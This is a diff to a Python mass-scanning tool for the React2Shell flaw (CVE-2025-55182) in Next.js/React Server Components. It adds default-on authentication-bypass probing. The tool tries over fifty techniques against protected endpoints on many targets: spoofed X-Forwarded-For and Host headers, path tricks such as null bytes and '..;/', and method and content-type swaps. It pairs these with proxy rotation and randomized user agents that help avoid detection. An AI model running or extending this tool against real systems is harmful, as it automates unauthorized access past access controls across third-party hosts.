@@ -4,8 +4,21 @@ React2Shell (CVE-2025-55182) Multi-Target Scanner with Proxy Support
 Includes WAF detection, Flight protocol checks
 Supports Webshare.io proxy rotation with health checks
 
-Version: v2.17
+Version: v2.18
 Updated: December 2025
+
+v2.18 Changes:
+- NEW: Auth bypass scanning for RSC endpoints (--auth-bypass flag, enabled by default)
+- Auto-tries 50+ bypass techniques when encountering 400/401/403 on RSC endpoints
+- Path manipulation bypasses (trailing slash, null byte, double slash, etc.)
+- Header injection bypasses (X-Original-URL, X-Forwarded-For, Host override, etc.)
+- HTTP method variation bypasses (GET, PUT, PATCH, OPTIONS)
+- Content-Type variation bypasses
+- Next.js specific header bypasses (Next-Action, RSC, Next-Router-State-Tree)
+- Alternative endpoint discovery for auth-protected RSC
+- Flight protocol detection on successful bypass attempts
+- Updated confidence scoring: +30 for auth bypass with Flight protocol, +15 for auth bypass only
+- Use --no-auth-bypass to disable auth bypass scanning
 
 v2.17 Changes:
 - Added internal domain pre-filtering (skips .test., .internal., .corp., .local.)
@@ -263,6 +276,126 @@ USER_AGENTS = [
 ]
 
 
+def generate_auth_bypass_attempts(base_url, endpoint):
+    """
+    Generate various auth bypass attempts for testing RSC endpoints.
+    Returns list of (description, method, url, extra_headers) tuples.
+    Adapted from math_poc.py for use in scanning.
+    """
+    from urllib.parse import urlparse
+    parsed = urlparse(base_url)
+    host = parsed.netloc
+    scheme = parsed.scheme
+
+    bypasses = []
+
+    # === PATH MANIPULATION ===
+    path_variations = [
+        (f"{endpoint}/", "Trailing slash"),
+        (f"{endpoint}.", "Trailing dot"),
+        (f"{endpoint}%00", "Null byte"),
+        (f"{endpoint}%20", "Trailing space (encoded)"),
+        (f"//{endpoint}", "Double slash prefix"),
+        (f"{endpoint}//", "Double slash suffix"),
+        (f"{endpoint}/.", "Slash-dot suffix"),
+        (f"{endpoint}..;/", "Path traversal semicolon"),
+        (f"{endpoint}%2f", "Encoded slash suffix"),
+        (endpoint.upper(), "Uppercase path"),
+        (endpoint.replace('_', '%5f'), "Encoded underscore"),
+        (f"{endpoint}?", "Empty query string"),
+        (f"{endpoint}#", "Empty fragment"),
+        (f"{endpoint};", "Semicolon suffix"),
+    ]
+
+    for path, desc in path_variations:
+        url = f"{scheme}://{host}{path}"
+        bypasses.append((f"Path: {desc}", "POST", url, {}))
+
+    # === METHOD VARIATION ===
+    base_test_url = f"{scheme}://{host}{endpoint}"
+    for method in ["GET", "PUT", "PATCH", "OPTIONS"]:
+        bypasses.append((f"Method: {method}", method, base_test_url, {}))
+
+    # === HEADER INJECTION (Reverse Proxy Bypass) ===
+    header_bypasses = [
+        {"X-Original-URL": endpoint},
+        {"X-Rewrite-URL": endpoint},
+        {"X-Forwarded-For": "127.0.0.1"},
+        {"X-Forwarded-Host": "localhost"},
+        {"X-Real-IP": "127.0.0.1"},
+        {"X-Custom-IP-Authorization": "127.0.0.1"},
+        {"X-Forwarded-For": "127.0.0.1", "X-Forwarded-Host": "localhost"},
+        {"Host": "localhost"},
+        {"X-Host": "localhost"},
+        {"X-Forwarded-Server": "localhost"},
+        {"X-HTTP-Host-Override": "localhost"},
+        {"Forwarded": "for=127.0.0.1;host=localhost"},
+    ]
+
+    for headers in header_bypasses:
+        header_desc = ", ".join(f"{k}={v}" for k, v in headers.items())
+        bypasses.append((f"Header: {header_desc[:50]}", "POST", base_test_url, headers))
+
+    # === CONTENT-TYPE VARIATION ===
+    content_types = [
+        "application/json",
+        "application/x-www-form-urlencoded",
+        "text/plain",
+        "application/xml",
+        "",  # No content-type
+    ]
+
+    for ct in content_types:
+        ct_desc = ct if ct else "(none)"
+        bypasses.append((f"Content-Type: {ct_desc}", "POST", base_test_url, {"Content-Type-Override": ct}))
+
+    # === NEXT.JS SPECIFIC ===
+    nextjs_headers = [
+        {"Next-Action": ""},
+        {"Next-Action": "__next_action__"},
+        {"Next-Router-State-Tree": "[]"},
+        {"RSC": "1"},
+        {"Next-Router-Prefetch": "1"},
+    ]
+
+    for headers in nextjs_headers:
+        header_desc = ", ".join(f"{k}={v}" for k, v in headers.items())
+        bypasses.append((f"Next.js: {header_desc}", "POST", base_test_url, headers))
+
+    # === ALTERNATIVE ENDPOINTS ===
+    alt_endpoints = [
+        "/api/__nextjs_action",
+        "/__nextjs_original-stack-frame",
+        "/_next/data/development/index.json",
+        "/_next/data/BUILD_ID/index.json",
+        "/api/rsc",
+        "/api/invoke",
+        "/_next/rsc/",
+        "/_rsc",
+    ]
+
+    for alt_ep in alt_endpoints:
+        url = f"{scheme}://{host}{alt_ep}"
+        bypasses.append((f"Endpoint: {alt_ep}", "POST", url, {}))
+
+    return bypasses
+
+
+# Flight protocol patterns for detecting RSC responses
+FLIGHT_PROTOCOL_PATTERNS = {
+    r'\$L\d+': 'Lazy component reference',
+    r'\$T\d+': 'Template reference',
+    r'\["\$","': 'Stream format start',
+    r'"createFromFetch"': 'Client deserializer',
+    r'react-server-dom': 'RSC DOM package',
+    r'\$undefined': 'Undefined marker',
+    r'\$Sreact': 'React symbol',
+    r'Symbol\(react': 'React symbol ref',
+    r'react\.element': 'React element marker',
+    r'react\.suspense': 'React suspense marker',
+}
+
+
 class ProxyManager:
     """Manages proxy rotation with health checks or single rotating endpoint"""
 
@@ -471,7 +604,8 @@ class ProxyManager:
 class ReactScanner:
     def __init__(self, timeout=20, threads=5, verbose=False, delay=1,
                  random_delay=True, proxy_manager=None, verify_ssl=False,
-                 ca_cert=None, skip_internal=True, enable_cache=True):
+                 ca_cert=None, skip_internal=True, enable_cache=True,
+                 enable_auth_bypass=True):
         self.timeout = timeout
         self.threads = threads
         self.verbose = verbose
@@ -482,6 +616,7 @@ class ReactScanner:
         self.ca_cert = ca_cert  # Path to custom CA cert bundle or directory
         self.skip_internal = skip_internal  # Skip internal domains
         self.enable_cache = enable_cache  # Enable response caching
+        self.enable_auth_bypass = enable_auth_bypass  # Enable auth bypass testing on RSC endpoints
         self._request_count = 0
         self._request_count_lock = threading.Lock()
 
@@ -491,6 +626,8 @@ class ReactScanner:
         self._skipped_internal = 0
         self._skipped_dead = 0
         self._cache_hits = 0
+        self._auth_bypass_attempts = 0
+        self._auth_bypass_successes = 0
 
     @property
     def request_count(self):
@@ -987,8 +1124,351 @@ class ReactScanner:
                         'flight_protocol': False
                     })
                     self.log(f"Found RSC endpoint: {test_url} (Status: {response.status_code})", "FOUND")
-        
+
         return found_endpoints
+
+    def try_auth_bypass_for_endpoint(self, url, endpoint):
+        """
+        Try various auth bypass techniques for a specific RSC endpoint.
+        Called when endpoint returns 400, 401, or 403.
+        Returns auth bypass results including successful bypasses and Flight protocol detection.
+        """
+        bypass_results = {
+            'tested': True,
+            'total_attempts': 0,
+            'successful_bypasses': [],
+            'interesting_responses': [],
+            'flight_protocol_on_bypass': False,
+            'flight_markers_found': [],
+            'best_bypass': None,
+        }
+
+        if not self.enable_auth_bypass:
+            bypass_results['tested'] = False
+            return bypass_results
+
+        bypasses = generate_auth_bypass_attempts(url, endpoint)
+        bypass_results['total_attempts'] = len(bypasses)
+
+        self.log(f"Testing {len(bypasses)} auth bypass techniques for {endpoint}...", "INFO")
+
+        for i, bypass_info in enumerate(bypasses):
+            desc, method, bypass_url, extra_headers = bypass_info
+            self._auth_bypass_attempts += 1
+
+            # Rate limit to avoid overwhelming target
+            if i > 0 and i % 10 == 0:
+                time.sleep(0.5)
+
+            # Build headers
+            headers = {
+                'Content-Type': 'text/x-component',
+                'Next-Action': 'test',
+                'RSC': '1',
+                'User-Agent': self.get_random_user_agent(),
+            }
+
+            # Handle content-type override
+            extra_headers_copy = extra_headers.copy()
+            if 'Content-Type-Override' in extra_headers_copy:
+                ct = extra_headers_copy.pop('Content-Type-Override')
+                if ct:
+                    headers['Content-Type'] = ct
+                else:
+                    del headers['Content-Type']
+
+            # Merge extra headers
+            headers.update(extra_headers_copy)
+
+            try:
+                response = self.make_request(
+                    bypass_url,
+                    method=method,
+                    headers=headers
+                )
+
+                if not response:
+                    continue
+
+                status = response.status_code
+
+                # Success = not 401/403 (got past authentication)
+                if status not in [401, 403]:
+                    # Check for Flight protocol markers in response
+                    is_rsc = False
+                    flight_markers = []
+
+                    if response.text:
+                        for pattern, description in FLIGHT_PROTOCOL_PATTERNS.items():
+                            if re.search(pattern, response.text):
+                                is_rsc = True
+                                flight_markers.append(description)
+
+                    # Also check Content-Type
+                    content_type = response.headers.get('Content-Type', '')
+                    if 'text/x-component' in content_type or 'rsc' in content_type.lower():
+                        is_rsc = True
+                        flight_markers.append('RSC content-type')
+
+                    if status == 200:
+                        self._auth_bypass_successes += 1
+                        bypass_entry = {
+                            'technique': desc,
+                            'method': method,
+                            'url': bypass_url,
+                            'status': status,
+                            'flight_protocol': is_rsc,
+                            'flight_markers': flight_markers,
+                            'response_preview': response.text[:200] if response.text else ''
+                        }
+                        bypass_results['successful_bypasses'].append(bypass_entry)
+
+                        if is_rsc:
+                            bypass_results['flight_protocol_on_bypass'] = True
+                            bypass_results['flight_markers_found'].extend(flight_markers)
+                            self.log(f"[\033[92m✓\033[0m] AUTH BYPASS + RSC: {desc} - HTTP {status}", "FOUND")
+
+                            # Track the best bypass (one with Flight protocol)
+                            if not bypass_results['best_bypass'] or not bypass_results['best_bypass'].get('flight_protocol'):
+                                bypass_results['best_bypass'] = bypass_entry
+                        else:
+                            self.log(f"[\033[93m?\033[0m] Auth bypass: {desc} - HTTP {status} (no RSC)", "FOUND")
+                            if not bypass_results['best_bypass']:
+                                bypass_results['best_bypass'] = bypass_entry
+
+                    elif status not in [401, 403, 404]:
+                        # Interesting non-auth response (400, 405, 500, etc.)
+                        bypass_results['interesting_responses'].append({
+                            'technique': desc,
+                            'method': method,
+                            'url': bypass_url,
+                            'status': status,
+                            'flight_protocol': is_rsc,
+                            'flight_markers': flight_markers,
+                        })
+
+                        if is_rsc:
+                            bypass_results['flight_protocol_on_bypass'] = True
+                            bypass_results['flight_markers_found'].extend(flight_markers)
+                            self.log(f"[\033[93m?\033[0m] Interesting + RSC: {desc} - HTTP {status}", "FOUND")
+
+            except Exception as e:
+                self.log(f"Bypass test error ({desc}): {str(e)[:50]}", "WARN")
+                continue
+
+        # Deduplicate flight markers
+        bypass_results['flight_markers_found'] = list(set(bypass_results['flight_markers_found']))
+
+        # Summary logging
+        if bypass_results['successful_bypasses']:
+            self.log(f"[\033[92mAUTH BYPASS\033[0m] Found {len(bypass_results['successful_bypasses'])} bypass(es) for {endpoint}", "FOUND")
+            if bypass_results['flight_protocol_on_bypass']:
+                self.log(f"[\033[91mCRITICAL\033[0m] Flight protocol confirmed on bypassed endpoint!", "FOUND")
+
+        return bypass_results
+
+    def check_rsc_endpoints_with_auth_bypass(self, url):
+        """
+        Check for RSC endpoints with automatic auth bypass testing.
+        Enhanced version of check_rsc_endpoints that tries bypasses on 401/403.
+        """
+        endpoints = [
+            '/_next/rsc',
+            '/api/__nextjs_action',
+            '/_next/data/development/index.json',
+            '/_next/data/production/index.json',
+            '/actions',
+            '/_next/data',
+            '/_rsc',
+            '/rsc',
+            '/__rsc__',
+            '/actions/rsc',
+            '/.next/server-reference-manifest.json',
+            '/_next/static/chunks/app-pages-manifest.json',
+            '/api/trpc',
+            '/api/action',
+            '/_next/server-action',
+        ]
+
+        found_endpoints = []
+        auth_bypass_results = {
+            'tested': False,
+            'endpoints_requiring_auth': [],
+            'bypasses_found': [],
+            'total_bypasses_attempted': 0,
+            'successful_bypass_count': 0,
+            'flight_protocol_on_bypass': False,
+        }
+
+        for endpoint in endpoints:
+            test_url = urljoin(url, endpoint)
+
+            # Try POST with RSC headers
+            response = self.make_request(
+                test_url,
+                method='POST',
+                headers={
+                    'Content-Type': 'text/x-component',
+                    'Next-Action': 'test',
+                    'RSC': '1'
+                }
+            )
+
+            if not response:
+                continue
+
+            status_code = response.status_code
+
+            # Check for auth-blocked responses - trigger auth bypass
+            if status_code in [401, 403] and self.enable_auth_bypass:
+                self.log(f"Auth blocked ({status_code}) on {endpoint} - trying bypasses...", "INFO")
+                auth_bypass_results['tested'] = True
+                auth_bypass_results['endpoints_requiring_auth'].append({
+                    'endpoint': endpoint,
+                    'status': status_code
+                })
+
+                # Try auth bypass techniques
+                bypass_result = self.try_auth_bypass_for_endpoint(url, endpoint)
+                auth_bypass_results['total_bypasses_attempted'] += bypass_result['total_attempts']
+
+                if bypass_result['successful_bypasses']:
+                    auth_bypass_results['successful_bypass_count'] += len(bypass_result['successful_bypasses'])
+                    auth_bypass_results['bypasses_found'].append({
+                        'endpoint': endpoint,
+                        'original_status': status_code,
+                        'bypasses': bypass_result['successful_bypasses'],
+                        'best_bypass': bypass_result['best_bypass'],
+                        'flight_protocol': bypass_result['flight_protocol_on_bypass'],
+                    })
+
+                    if bypass_result['flight_protocol_on_bypass']:
+                        auth_bypass_results['flight_protocol_on_bypass'] = True
+
+                    # Add the bypassed endpoint to found_endpoints
+                    if bypass_result['best_bypass']:
+                        found_endpoints.append({
+                            'url': bypass_result['best_bypass']['url'],
+                            'status': bypass_result['best_bypass']['status'],
+                            'method': bypass_result['best_bypass']['method'],
+                            'flight_protocol': bypass_result['best_bypass'].get('flight_protocol', False),
+                            'streaming': False,
+                            'markers': bypass_result['best_bypass'].get('flight_markers', []),
+                            'auth_bypass': True,
+                            'bypass_technique': bypass_result['best_bypass']['technique'],
+                        })
+
+            # Also try auth bypass on 400 status codes (may indicate RSC processing with auth issue)
+            elif status_code == 400 and self.enable_auth_bypass:
+                # First, check if there are Flight protocol markers in the 400 response
+                is_rsc = False
+                flight_markers_found = []
+
+                if response.text:
+                    for pattern, description in FLIGHT_PROTOCOL_PATTERNS.items():
+                        if re.search(pattern, response.text):
+                            is_rsc = True
+                            flight_markers_found.append(description)
+
+                if is_rsc:
+                    # Already have RSC, add normally
+                    found_endpoints.append({
+                        'url': test_url,
+                        'status': response.status_code,
+                        'method': 'POST',
+                        'flight_protocol': True,
+                        'streaming': False,
+                        'markers': flight_markers_found
+                    })
+                    self.log(f"RSC Flight protocol on 400: {test_url}", "FOUND")
+                else:
+                    # No Flight markers in 400 response - try auth bypasses
+                    self.log(f"Bad Request (400) on {endpoint} without RSC - trying bypasses...", "INFO")
+                    auth_bypass_results['tested'] = True
+
+                    bypass_result = self.try_auth_bypass_for_endpoint(url, endpoint)
+                    auth_bypass_results['total_bypasses_attempted'] += bypass_result['total_attempts']
+
+                    if bypass_result['successful_bypasses']:
+                        auth_bypass_results['successful_bypass_count'] += len(bypass_result['successful_bypasses'])
+                        auth_bypass_results['bypasses_found'].append({
+                            'endpoint': endpoint,
+                            'original_status': status_code,
+                            'bypasses': bypass_result['successful_bypasses'],
+                            'best_bypass': bypass_result['best_bypass'],
+                            'flight_protocol': bypass_result['flight_protocol_on_bypass'],
+                        })
+
+                        if bypass_result['flight_protocol_on_bypass']:
+                            auth_bypass_results['flight_protocol_on_bypass'] = True
+
+                        if bypass_result['best_bypass']:
+                            found_endpoints.append({
+                                'url': bypass_result['best_bypass']['url'],
+                                'status': bypass_result['best_bypass']['status'],
+                                'method': bypass_result['best_bypass']['method'],
+                                'flight_protocol': bypass_result['best_bypass'].get('flight_protocol', False),
+                                'streaming': False,
+                                'markers': bypass_result['best_bypass'].get('flight_markers', []),
+                                'auth_bypass': True,
+                                'bypass_technique': bypass_result['best_bypass']['technique'],
+                            })
+
+            # Normal response processing (200, 405, 500)
+            elif status_code in [200, 405, 500]:
+                is_rsc = False
+                flight_markers_found = []
+                streaming_detected = False
+
+                if response.text:
+                    for pattern, description in FLIGHT_PROTOCOL_PATTERNS.items():
+                        if re.search(pattern, response.text):
+                            is_rsc = True
+                            flight_markers_found.append(description)
+
+                # Check for streaming patterns
+                content_type = response.headers.get('Content-Type', '')
+                transfer_encoding = response.headers.get('Transfer-Encoding', '')
+
+                if 'text/x-component' in content_type:
+                    streaming_detected = True
+                    flight_markers_found.append('RSC content-type (text/x-component)')
+                if 'application/rsc+json' in content_type:
+                    streaming_detected = True
+                    flight_markers_found.append('RSC JSON content-type')
+                if 'chunked' in transfer_encoding:
+                    streaming_detected = True
+                    flight_markers_found.append('Chunked transfer (streaming)')
+
+                found_endpoints.append({
+                    'url': test_url,
+                    'status': response.status_code,
+                    'method': 'POST',
+                    'flight_protocol': is_rsc,
+                    'streaming': streaming_detected,
+                    'markers': flight_markers_found
+                })
+
+                if is_rsc:
+                    self.log(f"RSC Flight protocol CONFIRMED: {test_url} - {', '.join(flight_markers_found[:3])}", "FOUND")
+                elif streaming_detected:
+                    self.log(f"RSC streaming detected: {test_url}", "FOUND")
+                else:
+                    self.log(f"Found endpoint: {test_url} (Status: {response.status_code})", "FOUND")
+
+            # Also try GET for normal discovery
+            response = self.make_request(test_url)
+            if response and response.status_code in [200, 400, 405]:
+                if not any(e['url'] == test_url for e in found_endpoints):
+                    found_endpoints.append({
+                        'url': test_url,
+                        'status': response.status_code,
+                        'method': 'GET',
+                        'flight_protocol': False
+                    })
+                    self.log(f"Found RSC endpoint: {test_url} (Status: {response.status_code})", "FOUND")
+
+        return found_endpoints, auth_bypass_results
 
     def detect_server_actions(self, url, response):
         """
@@ -1967,10 +2447,12 @@ class ReactScanner:
                                    dynamic_functions=None, error_disclosure=None,
                                    webpack_analysis=None, route_handlers=None,
                                    client_rsc_calls=None, sourcemaps=None,
-                                   experimental=None, indirect=None):
+                                   experimental=None, indirect=None,
+                                   auth_bypass_results=None):
         """
         Calculate numerical confidence score (Suggestion 10)
         Returns score 0-100 and confidence level
+        v2.18: Added auth bypass scoring factors
         """
         score = 0
         factors = []
@@ -2115,6 +2597,32 @@ class ReactScanner:
         # End of v2.15 scoring factors
         # ============================================================
 
+        # ============================================================
+        # v2.18 AUTH BYPASS SCORING FACTORS
+        # ============================================================
+
+        # Auth bypass with Flight protocol confirmed (+30) - CRITICAL
+        if auth_bypass_results and auth_bypass_results.get('flight_protocol_on_bypass'):
+            score += 30
+            bypass_count = auth_bypass_results.get('successful_bypass_count', 0)
+            factors.append(f"+30: AUTH BYPASS + Flight protocol ({bypass_count} bypasses)")
+
+        # Auth bypass found without Flight protocol (+15) - Still significant
+        elif auth_bypass_results and auth_bypass_results.get('successful_bypass_count', 0) > 0:
+            bypass_count = auth_bypass_results.get('successful_bypass_count', 0)
+            score += 15
+            factors.append(f"+15: Auth bypass found ({bypass_count} bypasses, no RSC)")
+
+        # Endpoints requiring auth but no bypass (+5) - Indicates protected RSC
+        elif auth_bypass_results and auth_bypass_results.get('tested') and auth_bypass_results.get('endpoints_requiring_auth'):
+            auth_count = len(auth_bypass_results['endpoints_requiring_auth'])
+            score += 5
+            factors.append(f"+5: RSC endpoints require auth ({auth_count} protected)")
+
+        # ============================================================
+        # End of v2.18 scoring factors
+        # ============================================================
+
         # Cap score at 100
         score = min(score, 100)
         score = max(score, 0)
@@ -2136,7 +2644,7 @@ class ReactScanner:
         }
 
     def scan_target(self, url):
-        """Perform complete scan on a single target - v2.15 with 11 additional detection methods"""
+        """Perform complete scan on a single target - v2.18 with auth bypass scanning"""
         url = self.normalize_url(url)
         self.log(f"Scanning: {url}", "INFO")
 
@@ -2170,6 +2678,8 @@ class ReactScanner:
             'build_forensics': {},
             'experimental_features': {},
             'indirect_invocation': {},
+            # v2.18 new field
+            'auth_bypass': {},
         }
 
         # Step 1: Check for WAF protection
@@ -2193,8 +2703,13 @@ class ReactScanner:
         js_findings = self.check_javascript_bundles(url, response)
         result['findings'] = js_findings
 
-        # Step 4: Check for RSC endpoints (expanded in v2.14)
-        endpoints = self.check_rsc_endpoints(url)
+        # Step 4: Check for RSC endpoints with auth bypass (v2.18)
+        if self.enable_auth_bypass:
+            endpoints, auth_bypass_results = self.check_rsc_endpoints_with_auth_bypass(url)
+            result['auth_bypass'] = auth_bypass_results
+        else:
+            endpoints = self.check_rsc_endpoints(url)
+            result['auth_bypass'] = {'tested': False}
         result['endpoints'] = endpoints
 
         # Step 5: Detect Server Actions (Suggestion 2)
@@ -2270,6 +2785,10 @@ class ReactScanner:
         flight_endpoints = [e for e in endpoints if e.get('flight_protocol')]
         streaming_endpoints = [e for e in endpoints if e.get('streaming')]
 
+        # Get auth bypass summary for scan analysis
+        auth_bypass_info = result.get('auth_bypass', {})
+        auth_bypassed_endpoints = [e for e in endpoints if e.get('auth_bypass')]
+
         result['scan_analysis'] = {
             'js_bundles_found': js_findings.get('js_bundles_found', 0),
             'js_bundles_analyzed': js_findings.get('js_bundles_analyzed', 0),
@@ -2293,9 +2812,19 @@ class ReactScanner:
             'sourcemaps_exposed': sourcemaps.get('exposed', False),
             'experimental_features_detected': experimental.get('detected', False),
             'indirect_invocation_detected': indirect.get('detected', False),
+            # v2.18 auth bypass analysis fields
+            'auth_bypass_tested': auth_bypass_info.get('tested', False),
+            'auth_bypass_found': auth_bypass_info.get('successful_bypass_count', 0) > 0,
+            'auth_bypass_count': auth_bypass_info.get('successful_bypass_count', 0),
+            'auth_bypass_with_rsc': auth_bypass_info.get('flight_protocol_on_bypass', False),
+            'auth_protected_endpoints': len(auth_bypass_info.get('endpoints_requiring_auth', [])),
+            'endpoints_via_bypass': len(auth_bypassed_endpoints),
         }
 
         # Step 20: Calculate confidence score (with v2.15 factors)
+        # Get auth bypass results for scoring
+        auth_bypass = result.get('auth_bypass', {})
+
         score_result = self.calculate_confidence_score(
             js_findings, endpoints, header_indicators,
             server_actions, package_info, probe_result, waf_info,
@@ -2309,7 +2838,9 @@ class ReactScanner:
             client_rsc_calls=client_rsc_calls,
             sourcemaps=sourcemaps,
             experimental=experimental,
-            indirect=indirect
+            indirect=indirect,
+            # v2.18 new parameter
+            auth_bypass_results=auth_bypass
         )
 
         result['confidence_score'] = score_result['score']
@@ -2488,9 +3019,20 @@ def save_results(results, output_format='json', output_file=None):
 
 def main():
     parser = argparse.ArgumentParser(
-        description='React2Shell Scanner v2.17 - UPDATED December 2025',
+        description='React2Shell Scanner v2.18 - UPDATED December 2025',
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="""
+UPDATES in v2.18:
+  - NEW: Auth bypass scanning for RSC endpoints (--auth-bypass, enabled by default)
+  - Auto-tries 50+ bypass techniques when encountering 400/401/403 on RSC endpoints
+  - Path manipulation bypasses (trailing slash, null byte, double slash, etc.)
+  - Header injection bypasses (X-Original-URL, X-Forwarded-For, Host override, etc.)
+  - HTTP method variation bypasses (GET, PUT, PATCH, OPTIONS)
+  - Content-Type variation and Next.js specific header bypasses
+  - Flight protocol detection on successful bypass attempts
+  - Updated confidence scoring: +30 for auth bypass with Flight protocol
+  - Use --no-auth-bypass to disable auth bypass scanning
+
 UPDATES in v2.17:
   - Added internal domain pre-filtering (skips .test., .internal., .corp., .local.)
   - Added response caching to reduce bandwidth (package.json, manifests)
@@ -2629,6 +3171,12 @@ Examples:
     parser.add_argument('--nvd-api-key',
                        help='NVD API key for CVE lookups (or set NVD_API_KEY env var)')
 
+    # Auth bypass options (NEW in v2.18)
+    parser.add_argument('--auth-bypass', action='store_true', default=True,
+                       help='Enable auth bypass testing on RSC endpoints (default: enabled)')
+    parser.add_argument('--no-auth-bypass', action='store_true',
+                       help='Disable auth bypass testing (faster but may miss protected endpoints)')
+
     args = parser.parse_args()
 
     # Set up logging to file if requested
@@ -2641,11 +3189,11 @@ Examples:
     # Print banner
     print("""
 ╔═══════════════════════════════════════════════════════════════╗
-║       React2Shell Scanner v2.17 - UPDATED December 2025      ║
-║  CVE Correlation • Bandwidth Optimization • Smart Caching    ║
+║       React2Shell Scanner v2.18 - UPDATED December 2025      ║
+║    Auth Bypass • CVE Correlation • Bandwidth Optimization    ║
 ╚═══════════════════════════════════════════════════════════════╝
     """)
-    
+
     print("[!] THREAT ALERT: Active exploitation by APT groups")
     print("[!] Chinese threat actors exploiting since Dec 3, 2025")
     print()
@@ -2687,6 +3235,9 @@ Examples:
     skip_internal = not args.no_skip_internal
 
     # Initialize scanner with bandwidth optimization
+    # Determine auth bypass setting
+    enable_auth_bypass = not args.no_auth_bypass
+
     scanner = ReactScanner(
         timeout=args.timeout,
         threads=args.threads,
@@ -2697,12 +3248,14 @@ Examples:
         verify_ssl=args.verify_ssl,
         ca_cert=args.ca_cert,
         skip_internal=skip_internal,
-        enable_cache=not args.no_cache
+        enable_cache=not args.no_cache,
+        enable_auth_bypass=enable_auth_bypass
     )
 
     # Show optimization settings
     print(f"[+] Bandwidth optimization: {'enabled' if not args.no_cache else 'disabled'}")
     print(f"[+] Skip internal domains: {'enabled' if skip_internal else 'disabled'}")
+    print(f"[+] Auth bypass testing: {'enabled' if enable_auth_bypass else 'disabled'}")
 
     # Show CA cert status
     if args.ca_cert:
@@ -2755,6 +3308,17 @@ Examples:
     dead_stats = scanner.dead_host_tracker.get_stats()
     print(f"  - Hosts marked dead: {dead_stats['dead_hosts']}")
     print(f"  - Internal hosts detected: {dead_stats['internal_hosts']}")
+
+    # Auth bypass stats
+    if scanner.enable_auth_bypass:
+        print(f"\nAuth Bypass Testing:")
+        print(f"  - Total bypass attempts: {scanner._auth_bypass_attempts}")
+        print(f"  - Successful bypasses: {scanner._auth_bypass_successes}")
+        # Count targets with auth bypass findings
+        auth_bypass_targets = [r for r in results if r.get('auth_bypass', {}).get('successful_bypass_count', 0) > 0]
+        auth_bypass_with_rsc = [r for r in results if r.get('auth_bypass', {}).get('flight_protocol_on_bypass', False)]
+        print(f"  - Targets with bypasses found: {len(auth_bypass_targets)}")
+        print(f"  - Targets with RSC via bypass: {len(auth_bypass_with_rsc)}")
 
     print("=" * 60)
     
